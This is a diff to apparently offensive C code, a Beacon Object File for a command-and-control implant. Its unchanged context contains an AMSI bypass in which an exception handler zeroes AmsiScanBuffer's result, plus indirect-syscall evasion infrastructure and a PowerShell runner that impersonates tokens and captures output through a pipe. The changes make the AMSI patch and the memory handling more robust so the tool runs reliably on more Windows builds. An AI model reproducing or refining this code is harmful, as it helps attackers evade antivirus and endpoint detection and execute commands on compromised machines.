@@ -198,6 +198,12 @@ __attribute__((section(".data"))) PVOID  g_ret_gad = (PVOID)1; /* C3 (ret) gadge
 __attribute__((section(".data"))) WORD   g_sc_ssn = 1;
 /* _pad prevents linker from merging g_sc_ssn with adjacent symbol */
 __attribute__((section(".data"))) WORD   g_sc_pad = 0xCCCC;
+/* cli4bofs EAX zeroing -- volatile prevents dead-store elimination.
+ * ZERO_G_INIT forces the store through a register so EAX is zeroed;
+ * a plain g_init=0 compiles to movl $0,addr(%rip) which is
+ * immediate-to-memory and leaves EAX untouched. */
+__attribute__((section(".data"))) static volatile int g_init = 1;
+#define ZERO_G_INIT() do { int _z = 0; g_init = _z; (void)_z; } while(0)
 
 /* FNV-1a hash for export name resolution */
 static ULONG Fnv1a(const char *s) {
@@ -390,8 +396,12 @@ LONG WINAPI VehCb(PEXCEPTION_POINTERS pEx)
     PCONTEXT ctx = pEx->ContextRecord;
     if (ea == g_bp0) {
         ULONG_PTR *stk = (ULONG_PTR*)ctx->Rsp;
-        PVOID pResult = (PVOID)stk[6];
-        if (pResult) *(int*)pResult = 0;
+        ULONG_PTR result_val = stk[6];
+        /* Validate pResult is a plausible user-mode pointer before writing.
+         * On newer builds AmsiScanBuffer's ABI may differ; writing to an
+         * invalid address would cause ACCESS_VIOLATION inside the VEH. */
+        if (result_val > 0x10000 && result_val < 0x7FFFFFFEFFFF)
+            *(int*)(PVOID)result_val = 0;
         ctx->Rax = 0; ctx->Rip = stk[0]; ctx->Rsp += 8;
         ctx->Dr0 = (DWORD64)(ULONG_PTR)g_bp0; ctx->Dr7 |= 1;
         return EXCEPTION_CONTINUE_EXECUTION;
@@ -778,12 +788,18 @@ static void ExecPS(const char *command, int cLen)
         return;
     }
 
-    /* 2. Build PS wrapper
-     *
-     * CRITICAL: Pipe writer must be set up FIRST, before any impersonation.
-     * If WindowsIdentity throws, we need the pipe to capture the error.
-     * Impersonation goes inside the try{} block. */
-    char pfx[1024];
+    /* Heap-allocated prefix buffer. Stack allocation of pfx + sfx arrays
+     * pushed the total frame past the page boundary, triggering
+     * ACCESS_VIOLATION on builds where the COFF loader's stack reserve
+     * is tight. Using heap for pfx and static for sfx keeps the frame
+     * well under 4096 bytes. */
+    char *pfx = (char*)MSVCRT$calloc(1024, 1);
+    if (!pfx) {
+        BeaconPrintf(CALLBACK_ERROR, "[!] E07");
+        NTDLL$NtClose(hR); NTDLL$NtClose(hW);
+        if (hThrToken) NTDLL$NtClose(hThrToken);
+        return;
+    }
     if (hThrToken) {
         MSVCRT$sprintf(pfx,
             "$_h=[IntPtr]::new(%lld);"
@@ -809,9 +825,9 @@ static void ExecPS(const char *command, int cLen)
             "try{$_r=",
             (long long)(ULONG_PTR)hW);
     }
-
-    /* Suffix: capture output + undo impersonation if active */
-    char sfx_imp[] =
+    /* Suffix: capture output + undo impersonation if active.
+     * Static const to keep them in .rdata instead of copying to stack. */
+    static const char sfx_imp_data[] =
         " 2>&1|Out-String -Width 4096;"
         "if($_r){$_w.Write($_r)}else{$_w.Write('(no output)')}"
         "}catch{"
@@ -822,7 +838,7 @@ static void ExecPS(const char *command, int cLen)
         "};"
         "$_w.Flush();$_w.Close();$_fs.Close()";
 
-    char sfx_plain[] =
+    static const char sfx_plain_data[] =
         " 2>&1|Out-String -Width 4096;"
         "if($_r){$_w.Write($_r)}else{$_w.Write('(no output)')}"
         "}catch{"
@@ -830,12 +846,13 @@ static void ExecPS(const char *command, int cLen)
         "};"
         "$_w.Flush();$_w.Close();$_fs.Close()";
 
-    char *sfx = hThrToken ? sfx_imp : sfx_plain;
+    const char *sfx = hThrToken ? sfx_imp_data : sfx_plain_data;
     int pL = (int)MSVCRT$strlen(pfx), xL = (int)MSVCRT$strlen(sfx);
     int tot = pL + cLen + xL + 1;
     char *full = (char*)MSVCRT$calloc(tot, 1);
     if (!full) {
         BeaconPrintf(CALLBACK_ERROR, "[!] E07");
+        MSVCRT$memset(pfx, 0, 1024); MSVCRT$free(pfx);
         NTDLL$NtClose(hR); NTDLL$NtClose(hW);
         if (hThrToken) NTDLL$NtClose(hThrToken);
         return;
@@ -845,6 +862,7 @@ static void ExecPS(const char *command, int cLen)
     MSVCRT$memcpy(full+p, command, cLen); p += cLen;
     MSVCRT$memcpy(full+p, sfx, xL); p += xL;
     full[p] = 0;
+    MSVCRT$memset(pfx, 0, 1024); MSVCRT$free(pfx);
 
     LPWSTR wS = U2W(full, p);
     MSVCRT$memset(full, 0, tot); MSVCRT$free(full);
@@ -951,27 +969,27 @@ PsEnd:
 
 void go(char *args, int alen)
 {
-    if (alen == 0) { BeaconPrintf(CALLBACK_ERROR, "[!] E00"); return; }
+    if (!args || alen == 0) { BeaconPrintf(CALLBACK_ERROR, "[!] E00"); ZERO_G_INIT(); return; }
 
     datap parser;
     BeaconDataParse(&parser, args, alen);
     int mode = BeaconDataInt(&parser);
     int dL = 0;
     char *data = BeaconDataExtract(&parser, &dL);
-    if (!data || dL <= 1) { BeaconPrintf(CALLBACK_ERROR, "[!] E00"); return; }
+    if (!data || dL <= 1) { BeaconPrintf(CALLBACK_ERROR, "[!] E00"); ZERO_G_INIT(); return; }
     int dataLen = dL - 1;
 
     /* Mode 2: Echo — send text via BeaconOutput (preserves newlines).
      * Used by Python handler for usage/help display. */
     if (mode == 2) {
         BeaconOutput(CALLBACK_OUTPUT, data, dataLen);
-        return;
+        ZERO_G_INIT(); return;
     }
 
     /* Initialize PEB-based indirect syscall infrastructure */
     if (!ScInit()) {
         BeaconPrintf(CALLBACK_ERROR, "[!] E09");
-        return;
+        ZERO_G_INIT(); return;
     }
 
     if (mode == 1) {
@@ -981,4 +999,5 @@ void go(char *args, int alen)
     }
 
     ScScrub();
+    ZERO_G_INIT();
 }
